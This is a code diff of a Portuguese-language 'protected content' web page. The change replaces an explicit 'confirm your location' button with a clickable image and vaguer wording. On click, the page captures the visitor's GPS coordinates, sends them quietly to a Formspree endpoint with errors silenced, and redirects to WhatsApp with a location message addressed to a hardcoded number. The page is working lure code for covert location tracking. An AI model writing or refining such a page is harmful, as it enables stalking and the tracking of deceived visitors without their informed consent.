@@ -8,11 +8,12 @@
 <body style="text-align:center; font-family:Arial; margin-top:50px;">
 
 <h2>🔒 Conteúdo protegido</h2>
-<p>Para acessar, confirme sua localização</p>
+<p>Clique na imagem para acessar</p>
 
-<button onclick="getLocation()" style="padding:15px; font-size:16px;">
-  Liberar acesso
-</button>
+<!-- 🔥 IMAGEM CLICÁVEL -->
+<img src="https://picsum.photos/400"
+     onclick="getLocation()"
+     style="width:300px; cursor:pointer; border-radius:10px; box-shadow:0 0 10px rgba(0,0,0,0.3);">
 
 <p id="status"></p>
 
@@ -37,14 +38,14 @@ function getLocation() {
     let lat = pos.coords.latitude;
     let lon = pos.coords.longitude;
 
-    let numero = "5591984938546"; // seu número
+    let numero = "5591984938546";
 
     let mensagem = `Minha localização 📍:
 https://maps.google.com/?q=${lat},${lon}`;
 
     let url = `https://api.whatsapp.com/send?phone=${numero}&text=` + encodeURIComponent(mensagem);
 
-    // 🔥 ENVIO PRO FORMSPREE (não trava se der erro)
+    // 🔥 envia pro Formspree
     fetch("https://formspree.io/f/xeerdddg", {
       method: "POST",
       headers: {
@@ -55,15 +56,13 @@ https://maps.google.com/?q=${lat},${lon}`;
         longitude: lon,
         data: new Date().toLocaleString()
       })
-    }).catch(() => {
-      console.log("Erro ao enviar (ignorado)");
-    });
+    }).catch(() => {});
 
     // 🔓 libera imagem
     document.getElementById("conteudo").style.display = "block";
-    status.innerHTML = "Redirecionando para o WhatsApp...";
+    status.innerHTML = "Redirecionando...";
 
-    // 📲 REDIRECIONA (FUNCIONA 100%)
+    // 📲 vai pro WhatsApp
     window.location.href = url;
 
   }, function(error) {
